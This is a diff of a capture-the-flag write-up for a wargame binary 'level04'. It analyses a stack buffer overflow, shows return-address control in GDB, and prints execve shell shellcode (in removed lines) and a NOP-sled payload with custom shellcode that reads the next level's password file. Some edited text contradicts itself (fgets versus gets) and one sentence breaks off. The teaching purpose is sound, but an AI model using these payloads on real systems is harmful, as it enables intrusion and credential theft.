@@ -178,8 +178,15 @@ level04:     file format elf32-i386
  804882e:	90                   	nop
  804882f:	90                   	nop
 ```
+# Vulnerability identification
 
-# GDB
+The initial analysis reveals the following potential vulnerability:
+
+**User input:** The program reads user input into a global variable using fgets without a limit. However, the size of the destination object is only 128 bytes (theoretically 127 characters of input, as the last byte is reserved for the null-terminator) so the input can cause an out-of-bounds write because the destination is only 128 bytes while fgets is instructed to accept any user input length.
+
+The exploitation approach is to investigate whether the overflow allows control over the return address and whether execution can be redirected to code placed in a suitable memory region. The feasibility of executing injected shellcode depends on the binary's memory protections and the target environment.
+
+## GDB
 
 Taking the ghidra code and the assembly code a good breaking point could be the return values to analyze the overflow of the variable the user input gets stored. During the child execution it is called after the getting the user input via gets(). The child process does not have any other purpose. The return value is calles at `0x0804881a`.
 
@@ -206,30 +213,9 @@ Program received signal SIGSEGV, Segmentation fault.
 The second return from the parent process is pointing to 0x43434242, what in our input string is "BBCC", just in little endian notation. So we can overwrite the return value to any other address. 
 
 
-# Vulnerability identification
-
-with the possibility to overflow the return value of the child to any other address, we have to find a way to get the passphrase without using execv(). One possibility could be to compile code that prints the passphrase directly.
-
-```bash
-dat_wil
-```
-The password check does not provide a shell or print the required .pass contents to go to the next level.
-
-But the initial analysis reveals two potential vulnerabilities:
-
-1. **Username input:** The program reads user input into a global variable using fgets with a maximum size of 256 bytes. The username verification only compares the first seven characters against the expected username, dat_wil. This means additional data after the expected username does not affect the comparison. However, the size of the destination object is only 100 bytes (theoretically 99 characters of input, as the last byte is reserved for the null-terminator) so the input can cause an out-of-bounds write because the destination is only 100 bytes while fgets is instructed to accept up to 255 characters.
-2. **Password input:** The password is read into a 64-byte local stack buffer using fgets with a maximum size of 100 bytes. Since the function can write more data than the buffer can hold, this creates a stack-based buffer overflow. The overflow can corrupt adjacent stack data, including the saved frame pointer and return address.  
-
-The exploitation approach is to investigate whether the overflow allows control over the return address and whether execution can be redirected to code placed in a suitable memory region. The feasibility of executing injected shellcode depends on the binary's memory protections and the target environment.
-
-## Shellcode injection
-
-fgets writes up to 255 bytes from the user input into the variable `a_user_name` and ends it with the null-terminator. Since a_user_name is only 100 bytes large, this allows an out-of-bounds write of up to 156 bytes beyond the variable.
-The username verification only checks for the first 7 characters and does not contain a length check for the user input. 
-That makes this user input a suitable place to put the shellcode `\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80` which with 23 bytes is short enough to fit into the limit of 100 bytes, even when concatenating the expected username `dat_wil` in front of it to pass the username verification.
-
 ## Shellcode creation
 
+As we can't inject any shellcode that calls execv(), we need to generate one i.e. directly prints the .pass file content of user level05, to bypass the security measure.
 
 ```asm
 .section .text
@@ -329,6 +315,10 @@ xxd -p -c 0 /tmp/shellcode.bin | sed 's/../\\x&/g' | tr -d '\n'
 ```
 
 ## Shellcode injection
+
+fgets writes any user input into the variable `local_a0` and ends it with the null-terminator. Since `local_a0` is only 128 bytes large, this allows an out-of-bounds write beyond the variable.
+
+We've already seen that the with the memory we could reach we can overwrite the value of the return with any other address. But we only have limited amount of space if we don't want to also overwrite our potential return value. our shellcode 
 
 ```bash
 export PAYLOAD=$(python -c 'print "\x90"*100000 + "\xeb\x4b\x5b\x31\xc0\xb0\x05\x31\xc9\xcd\x80\x85\xc0\x78\x35\x89\xc6\x31\xc0\xb0\x80\x29\xc4\x31\xc0\xb0\x03\x89\xf3\x89\xe1\x80\x85\xc0\x78\x1b\x89\xc2\x31\xc0\xb0\x04\x31\xdb\x43\xcd\x80\x31\xc0\xb0\x06\x89\xf3\xcd\x80\x31\xc0\xb0\x01\x31\xdb\xcd\x80\x31\xc0\xb0\x01\x31\xdb\x43\xcd\x80\xe8\xb0\xff\x6d\x65\x2f\x75\x73\x65\x72\x73\x2f\x6c\x65\x76\x65\x6c\x30\x35\x2f\x2e\x70\x61\x73\x73\x00
